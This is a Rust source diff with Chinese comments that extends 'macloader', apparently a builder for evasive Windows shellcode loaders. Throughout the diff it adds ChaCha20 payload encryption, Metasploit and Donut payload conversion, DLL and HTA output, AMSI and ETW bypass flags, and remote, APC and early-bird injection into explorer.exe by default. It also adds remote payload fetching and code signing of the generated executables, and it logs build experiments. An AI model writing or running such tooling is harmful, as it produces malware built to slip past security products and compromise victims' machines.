@@ -5,13 +5,18 @@ use std::path::{Path, PathBuf};
 use std::process::Command;
 use std::time::{SystemTime, UNIX_EPOCH};
 
-use crate::builder::encode::{gen_payload_src, gen_random_tu, gen_remote_src, to_uuids};
+use crate::builder::convert;
+use crate::builder::emit;
+use crate::builder::encode::{
+    chacha20_xor, gen_payload_src_ex, gen_random_tu, gen_remote_src_ex, to_uuids,
+};
+use crate::builder::experiments;
 use crate::builder::hash::sha256_hex;
 use crate::builder::payload::parse_payload;
 use crate::builder::pe::{clear_checksum, fmt_ts, parse_datetime, patch_timestamp, set_file_time};
-use crate::builder::resource::{build_res_obj, resolve_subject};
-use crate::builder::rng::{rand_byte, rand_u64, seeded};
-use crate::builder::sign::{ensure_cert, sign_exe};
+use crate::builder::resource::resolve_subject;
+use crate::builder::rng::{next_call_seq, rand_byte, rand_u64, seeded};
+use crate::builder::sign::ensure_cert;
 use crate::builder::tools::{compiler, strip};
 use crate::builder::{validate, validate_output_file_name, GenOpts, GenResult, LOADER_SRC};
 
@@ -34,8 +39,14 @@ pub fn generate(opts: &GenOpts) -> GenResult {
         return fail(e, log);
     }
 
+    // 0. 非 EXE 形态直接走外壳生成器（DLL / HTA）
+    if let Some(r) = emit::emit(opts) {
+        log_experiment(opts, &r, "build");
+        return r;
+    }
+
     // 1. 解析 payload
-    let data = match parse_payload(&opts.payload) {
+    let data = match load_payload(opts) {
         Ok(d) => d,
         Err(e) => return fail(e, log),
     };
@@ -84,10 +95,20 @@ pub fn generate(opts: &GenOpts) -> GenResult {
         }
         other => other.to_string(),
     };
-    let key = match enc_kind.as_str() {
-        "raw" => opts.xor_key.map(|k| (k & 0xFF) as u8).unwrap_or(0),
-        "chunk" | "chunk_r" => 0u8, // 分块模式每块自带密钥
-        _ => opts.xor_key.map(|k| (k & 0xFF) as u8).unwrap_or_else(rand_byte),
+    let chacha = opts.cipher == "chacha20";
+    let (ck32, cnonce) = if chacha {
+        chacha_meta()
+    } else {
+        ([0u8; 32], [0u8; 12])
+    };
+    let key = if chacha {
+        0u8
+    } else {
+        match enc_kind.as_str() {
+            "raw" => opts.xor_key.map(|k| (k & 0xFF) as u8).unwrap_or(0),
+            "chunk" | "chunk_r" => 0u8, // 分块模式每块自带密钥
+            _ => opts.xor_key.map(|k| (k & 0xFF) as u8).unwrap_or_else(rand_byte),
+        }
     };
     let uuid = enc_kind == "uuid" && !remote;
     log.push_str(&format!(
@@ -143,7 +164,11 @@ pub fn generate(opts: &GenOpts) -> GenResult {
         .duration_since(UNIX_EPOCH)
         .map(|d| d.as_millis())
         .unwrap_or(0);
-    let tmp = std::env::temp_dir().join(format!("macloader_{stamp}"));
+    let tmp = std::env::temp_dir().join(format!(
+        "macloader_{stamp}_{}_{}",
+        std::process::id(),
+        next_call_seq()
+    ));
     if let Err(e) = fs::create_dir_all(&tmp) {
         return fail(format!("创建临时目录失败: {e}"), log);
     }
@@ -152,11 +177,26 @@ pub fn generate(opts: &GenOpts) -> GenResult {
     let obf_cpp = tmp.join("obf_random.cpp");
     let (src_code, define) = if remote {
         (
-            gen_remote_src(opts.remote_url.trim(), key, stomp_dll),
+            gen_remote_src_ex(
+                opts.remote_url.trim(),
+                key,
+                stomp_dll,
+                &opts.cipher,
+                &ck32,
+                &cnonce,
+            ),
             "USE_REMOTE".to_string(),
         )
     } else {
-        gen_payload_src(&data, key, &enc_kind, stomp_dll)
+        gen_payload_src_ex(
+            &data,
+            key,
+            &enc_kind,
+            stomp_dll,
+            &opts.cipher,
+            &ck32,
+            &cnonce,
+        )
     };
     if fs::write(&loader_cpp, LOADER_SRC).is_err() || fs::write(&embed_cpp, &src_code).is_err() {
         return fail("写入临时源码失败".into(), log);
@@ -183,7 +223,15 @@ pub fn generate(opts: &GenOpts) -> GenResult {
         } else {
             Some(opts.icon.trim())
         };
-        match build_res_obj(icon_spec, &tmp, &opts.arch, opts.res_full, decoy_path) {
+        match crate::builder::resource::build_res_obj_ext(
+            icon_spec,
+            &tmp,
+            &opts.arch,
+            opts.res_full,
+            decoy_path,
+            &opts.preset,
+            &opts.manifest,
+        ) {
             Ok(obj) => {
                 let mut what: Vec<&str> = Vec::new();
                 if icon_spec.is_some() {
@@ -232,7 +280,9 @@ pub fn generate(opts: &GenOpts) -> GenResult {
             .map(|s| s.to_string_lossy().to_string())
             .unwrap_or_else(|| "loader".into());
         let pl = out_dir.join(format!("{stem}.payload"));
-        let enc: Vec<u8> = if key != 0 {
+        let enc: Vec<u8> = if chacha {
+            chacha20_xor(&data, &ck32, &cnonce)
+        } else if key != 0 {
             data.iter().map(|b| b ^ key).collect()
         } else {
             data.clone()
@@ -288,6 +338,37 @@ pub fn generate(opts: &GenOpts) -> GenResult {
     if hs("diskssn") {
         args.push("-DHARDEN_DISKSSN".into());
     }
+    if hs("etwti") {
+        args.push("-DHARDEN_ETWTI".into());
+    }
+    if hs("amsi") {
+        args.push("-DHARDEN_AMSI".into());
+    }
+    if chacha {
+        args.push("-DENC_CHACHA".into());
+    }
+    match opts.inject.as_str() {
+        "remote" => args.push("-DINJECT_REMOTE".into()),
+        "apc" => args.push("-DINJECT_APC".into()),
+        "earlybird" => args.push("-DINJECT_EARLYBIRD".into()),
+        _ => {}
+    }
+    if opts.inject != "none" && !opts.inject.is_empty() {
+        let cfg = tmp.join("inject_cfg.cpp");
+        let target = if opts.inject_target.trim().is_empty() {
+            "explorer.exe"
+        } else {
+            opts.inject_target.trim()
+        };
+        let _ = fs::write(
+            &cfg,
+            format!(
+                "extern \"C\" const char *g_inject_target = \"{}\";\n",
+                target.replace('\\', "\\\\").replace('"', "\\\"")
+            ),
+        );
+        args.push(cfg.to_string_lossy().into());
+    }
     if stomp_on {
         args.push("-DHARDEN_STOMP".into());
     }
@@ -297,6 +378,7 @@ pub fn generate(opts: &GenOpts) -> GenResult {
     match opts.mode.as_str() {
         "fiber" => args.push("-DMODE_FIBER".into()),
         "callback" => args.push("-DMODE_CALLBACK".into()),
+        "auto" => args.push("-DMODE_AUTO".into()),
         _ => args.push("-DMODE_DIRECT".into()),
     }
     if opts.show_errors {
@@ -417,18 +499,39 @@ pub fn generate(opts: &GenOpts) -> GenResult {
             .file_stem()
             .map(|s| s.to_string_lossy().to_string())
             .unwrap_or_else(|| "Application".into());
-        let subject = resolve_subject(opts);
-        log.push_str(&format!("[8] 证书主题: {subject}\n"));
-        match ensure_cert(&subject) {
-            Ok((pfx, pass)) => match sign_exe(&out_exe, &pfx, &pass, &sign_name, &opts.tsa_url) {
-                Ok(_) => log.push_str(&format!(
-                    "[8] 已签名 · 时间戳: {}\n",
-                    if opts.tsa_url.trim().is_empty() {
-                        "无".to_string()
-                    } else {
-                        opts.tsa_url.clone()
-                    }
-                )),
+        // 外部 PFX 优先；否则按 subject 自签名。
+        let cert = if !opts.pfx.trim().is_empty() {
+            let p = PathBuf::from(opts.pfx.trim());
+            if !p.is_file() {
+                Err(format!("PFX 不存在: {}", p.display()))
+            } else {
+                Ok((p, opts.pfx_pass.clone()))
+            }
+        } else {
+            let subject = resolve_subject(opts);
+            log.push_str(&format!("[8] 证书主题: {subject}\n"));
+            ensure_cert(&subject)
+        };
+        match cert {
+            Ok((pfx, pass)) => match crate::builder::sign::sign_exe_ex(
+                &out_exe,
+                &pfx,
+                &pass,
+                &sign_name,
+                &opts.tsa_url,
+                &opts.sign_alg,
+            ) {
+                Ok(_) => {
+                    let v = crate::builder::sign::verify_signature(&out_exe)
+                        .map(|c| {
+                            format!(
+                                "(verify: integrity={} trusted={})",
+                                c.integrity, c.trusted
+                            )
+                        })
+                        .unwrap_or_else(|e| format!("(verify 失败: {e})"));
+                    log.push_str(&format!("[8] 已签名 {alg} · {v} · 时间戳: {}\n", if opts.tsa_url.trim().is_empty() { "无".to_string() } else { opts.tsa_url.clone() }, alg = opts.sign_alg));
+                }
                 Err(e) => log.push_str(&format!("[8] 签名失败(已跳过): {e}\n")),
             },
             Err(e) => log.push_str(&format!("[8] 证书准备失败(已跳过): {e}\n")),
@@ -454,7 +557,7 @@ pub fn generate(opts: &GenOpts) -> GenResult {
         &sha256[..16]
     ));
 
-    GenResult {
+    let result = GenResult {
         ok: true,
         log,
         output: out_exe.to_string_lossy().to_string(),
@@ -465,7 +568,63 @@ pub fn generate(opts: &GenOpts) -> GenResult {
         time_ts,
         sha256,
         payload_sha256,
+    };
+    log_experiment(opts, &result, "build");
+    result
+}
+
+fn chacha_meta() -> ([u8; 32], [u8; 12]) {
+    let mut k = [0u8; 32];
+    let mut n = [0u8; 12];
+    for b in k.iter_mut() {
+        *b = rand_byte();
     }
+    for b in n.iter_mut() {
+        *b = rand_byte();
+    }
+    (k, n)
+}
+
+/// 统一载荷入口：支持 `msf:` / `donut:` 转换规格，其余走 parse_payload。
+pub fn load_payload(opts: &GenOpts) -> Result<Vec<u8>, String> {
+    if convert::is_spec(&opts.payload) {
+        let tmp = std::env::temp_dir().join(format!(
+            "macloader_convert_{}_{}",
+            std::process::id(),
+            next_call_seq()
+        ));
+        fs::create_dir_all(&tmp).map_err(|e| format!("创建转换临时目录失败: {e}"))?;
+        let r = convert::resolve(&opts.payload, &tmp);
+        let _ = fs::remove_dir_all(&tmp);
+        r
+    } else {
+        parse_payload(&opts.payload)
+    }
+}
+
+/// 构建结果落实验库（失败也记，便于回看「这组参数根本编译不过」）。
+pub fn log_experiment(opts: &GenOpts, r: &GenResult, kind: &str) {
+    let rec = experiments::Record {
+        ts: SystemTime::now()
+            .duration_since(UNIX_EPOCH)
+            .map(|d| d.as_secs() as i64)
+            .unwrap_or(0),
+        kind: kind.into(),
+        label: opts.out_name.clone(),
+        sha256: r.sha256.clone(),
+        size: r.size,
+        score: None,
+        verify_ok: None,
+        verify_backend: String::new(),
+        seed: crate::builder::rng::configured_seed(),
+        opts: serde_json::to_value(opts).unwrap_or(serde_json::Value::Null),
+        note: if r.ok {
+            String::new()
+        } else {
+            r.log.lines().last().unwrap_or("").to_string()
+        },
+    };
+    let _ = experiments::append(&rec);
 }
 
 #[cfg(test)]
@@ -499,6 +658,19 @@ mod tests {
             cert_subject: String::new(),
             protect: d_prot(),
             anti_strict: false,
+            preset: String::new(),
+            manifest: String::new(),
+            emit: crate::builder::d_emit(),
+            cipher: crate::builder::d_cipher(),
+            inject: crate::builder::d_inject(),
+            inject_target: String::new(),
+            pfx: String::new(),
+            pfx_pass: String::new(),
+            sign_alg: crate::builder::d_sign_alg(),
+            yara_dir: String::new(),
+            verify_backend: String::new(),
+            verify_cmd: String::new(),
+            verify_timeout: crate::builder::d_verify_timeout(),
         }
     }
 
